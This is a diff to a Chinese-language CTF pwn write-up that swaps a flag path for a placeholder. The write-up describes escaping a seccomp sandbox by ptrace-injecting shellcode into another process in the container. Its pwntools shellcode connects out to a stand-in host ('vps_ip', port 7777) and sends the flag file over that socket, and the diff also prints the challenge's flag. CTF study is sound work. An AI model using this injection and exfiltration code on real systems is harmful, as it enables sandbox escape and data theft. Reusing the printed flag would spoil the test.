@@ -5,7 +5,7 @@ year: 2024
 difficulty: hard
 vuln_type: [pwn_unknown, shellcode, syscall]
 tags: [seccomp只允许ptrace/read/wait4, ptrace注入, shellcode注入1号进程, PTRACE_POKETEXT, PTRACE_SETREGS, PTRACE_DETACH, PTRACE_KILL sleep, mmap rwx 0x1000, libc可执行段]
-attack_chain: 加载 seccomp → mmap 0x1000 rwx → 读 shellcode → 跳到 shellcode → ptrace ATTACH PID=1 (/bin/sh) → wait4 → PTRACE_GETREGS 取用户态寄存器 → 通过 r10/regs 算 libc 基址 → PTRACE_POKETEXT 写 sleep infinity 进程内的 libc 可执行段 → PTRACE_SETREGS 改 rip 跳到 shellcode → PTRACE_DETACH → 杀 PID=15 (sleep) 触发执行 → shellcode connect 外网 + open /home/sectest/flag + sendfile
+attack_chain: 加载 seccomp → mmap 0x1000 rwx → 读 shellcode → 跳到 shellcode → ptrace ATTACH PID=1 (/bin/sh) → wait4 → PTRACE_GETREGS 取用户态寄存器 → 通过 r10/regs 算 libc 基址 → PTRACE_POKETEXT 写 sleep infinity 进程内的 libc 可执行段 → PTRACE_SETREGS 改 rip 跳到 shellcode → PTRACE_DETACH → 杀 PID=15 (sleep) 触发执行 → shellcode connect 外网 + open <WORKDIR>/flag + sendfile
 key_payload: seccomp_init(SCMP_ACT_KILL) + rule_add(ALLOW, ptrace/read/wait4) ; PTRACE_POKETEXT +0x77ae ; PTRACE_POKEDATA +0x29db4 ; flag{4297f44b13955235245b2497399d7a93}
 one_liner: seccomp 三 syscall + ptrace 注入 1 号进程 + 改 sleep 的 rip 跑 shellcode。
 lesson: 沙盒类 pwn 关键在 ptrace 注入到同 docker 内其他进程（通常有 sleep infinity）借其身份开 IO。
@@ -63,7 +63,7 @@ sc += 'mov r12, qword ptr [r10+128]; sub r12, 0x1000; and r12, ~0xfff;'   # 可�
 
 # POKEDATA 写 shellcode 到 r12
 pid_sc = shellcraft.connect('xxx', 7777)
-pid_sc += shellcraft.open('/home/sectest/flag', 0, 0)
+pid_sc += shellcraft.open('<WORKDIR>/flag', 0, 0)
 pid_sc += shellcraft.sendfile(3, 4, 0, 0x100)
 pid_sc += shellcraft.exit(0)
 pid_sc = reverse_groups(asm(pid_sc)).hex()
@@ -94,7 +94,7 @@ p.send(asm(sc))
 
 ```python
 pid_sc = shellcraft.connect('vps_ip', 7777)   # 反向外连
-pid_sc += shellcraft.open('/home/sectest/flag', 0, 0)
+pid_sc += shellcraft.open('<WORKDIR>/flag', 0, 0)
 pid_sc += shellcraft.sendfile(3, 4, 0, 0x100)  # fd=3 socket, fd=4 flag
 pid_sc += shellcraft.exit(0)
 ```
